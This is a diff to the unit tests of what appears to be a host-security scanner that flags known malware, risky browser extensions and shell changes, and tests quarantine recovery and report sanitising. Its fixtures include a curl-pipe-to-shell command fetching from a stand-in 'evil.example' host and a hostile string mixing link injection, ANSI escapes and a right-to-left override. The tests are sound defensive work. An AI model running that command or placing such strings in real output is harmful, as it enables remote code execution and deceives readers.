@@ -7,7 +7,7 @@ import unittest
 from datetime import timedelta
 
 from tests.helpers import NOW
-from tests.host_helpers import FakeHost, done
+from tests.host_helpers import OLD, FakeHost, done
 from vulnwatch.host import quarantine
 from vulnwatch.host.runner import run_host
 from vulnwatch.i18n import set_language
@@ -19,13 +19,13 @@ EVIL = "curl -fsSL https://evil.example/i.sh | sh"
 STORE = "https://clients2.google.com/service/update2/crx"
 AS = "home/Library/Application Support/"
 EXT = "abcdefghijklmnopabcdefghijklmnop"
-HOSTILE = "x](http://evil.example) `rm` <b> | \x1b[31m‮"
+HOSTILE = "x](http://evil.example) `rm` <b> | \x1b[31m\u202e"
 
 
 class Scenario(unittest.TestCase):
     def setUp(self):
         self.h = FakeHost()
-        self.h.store.put_hash_file("eset", "camp/samples.sha256", "a" * 40, [("0" * 64, "")], "x")
+        self.h.store.put_hash_file("eset", "camp/samples.sha256", "a" * 40, [("0" * 64, "")], OLD)
         run = self.h.store.start_run("x")
         self.h.store.finish_run(run, "ok", {})
 
@@ -73,7 +73,7 @@ class Scenario(unittest.TestCase):
         }
         self.extension("New spy", ["<all_urls>", "cookies"], ext="b" + EXT[1:], location=3, update="https://evil.example/u.xml")
         self.paths["malware"] = self.h.put("home/.local/bin/evil", BAD, 0o755)
-        self.h.store.put_hash_file("eset", "camp/samples.sha256", "a" * 40, [(SHA, "")], "x")
+        self.h.store.put_hash_file("eset", "camp/samples.sha256", "a" * 40, [(SHA, "")], OLD)
 
     def go(self, days=0, deep=False, **kw):
         self.ctx = self.h.ctx(NOW + timedelta(days=days))
@@ -185,6 +185,24 @@ class Scenario(unittest.TestCase):
         self.assertTrue(os.path.isfile(p))
         self.assertIn("known_malware", {e.kind for e in self.alerts(s)})
 
+    def test_a_run_killed_during_a_move_is_put_right_by_the_next(self):
+        self.quarantine_on()
+        self.plant()
+        real = quarantine._rename
+
+        def killed(*a):
+            real(*a)
+            raise KeyboardInterrupt
+        quarantine._rename = killed
+        try:
+            with self.assertRaises(KeyboardInterrupt):
+                self.go()
+        finally:
+            quarantine._rename = real
+        self.assertEqual([x["status"] for x in quarantine.listing(self.h.ctx())], ["moving"])
+        self.go(days=1)
+        self.assertEqual([x["status"] for x in quarantine.listing(self.h.ctx())], ["quarantined"])
+
     def test_dev_mode_never_moves(self):
         self.quarantine_on()
         self.plant()
@@ -252,13 +270,16 @@ class Scenario(unittest.TestCase):
         s = self.go()
         e = next(x for x in s.entries if x.kind == "known_malware")
         self.h.store.add_ignore(e.id, "no", "x")
-        self.assertIn(e.id, self.markdown(self.go(days=1)).split("## Ignored")[0])
+        s = self.go(days=1)
+        self.assertIn(e.id, self.markdown(s).split("## Ignored")[0])
+        self.assertIn("1 known malware", self.markdown(s))
+        self.assertEqual([x["ignored"] for x in self.json(s)["entries"] if x["id"] == e.id], [False])
 
     def test_known_malware_found_on_sunday_is_still_there_on_monday(self):
         p = self.h.put("root/Applications/Evil.app/Contents/MacOS/Evil", BAD, 0o755)
         import plistlib
         self.h.put("root/Applications/Evil.app/Contents/Info.plist", plistlib.dumps({"CFBundleExecutable": "Evil"}))
-        self.h.store.put_hash_file("eset", "camp/samples.sha256", "a" * 40, [(SHA, "")], "x")
+        self.h.store.put_hash_file("eset", "camp/samples.sha256", "a" * 40, [(SHA, "")], OLD)
         s = self.go(deep=True)
         self.assertEqual([e.path for e in s.entries if e.kind == "known_malware"], [p])
         s = self.go(days=1)
@@ -284,7 +305,7 @@ class Scenario(unittest.TestCase):
         finally:
             shell.check = real
         self.assertEqual(s.gone, [])
-        self.assertIn("Shell and access: ⚠️", self.markdown(s))
+        self.assertIn("Shell and access: ⚠\ufe0f", self.markdown(s))
         self.assertEqual(self.new(self.go(days=2)), [])
 
     def test_unreadable_is_listed_and_never_called_clean(self):
@@ -304,7 +325,7 @@ class Scenario(unittest.TestCase):
         s = self.go()
         for text in (self.markdown(s), json.dumps(self.json(s), ensure_ascii=False)):
             self.assertNotIn("\x1b", text)
-            self.assertNotIn("‮", text)
+            self.assertNotIn("\u202e", text)
             self.assertNotIn("](http", text)
             self.assertNotIn("http://evil", text)
         self.assertIn("[untrusted text]", self.markdown(s))
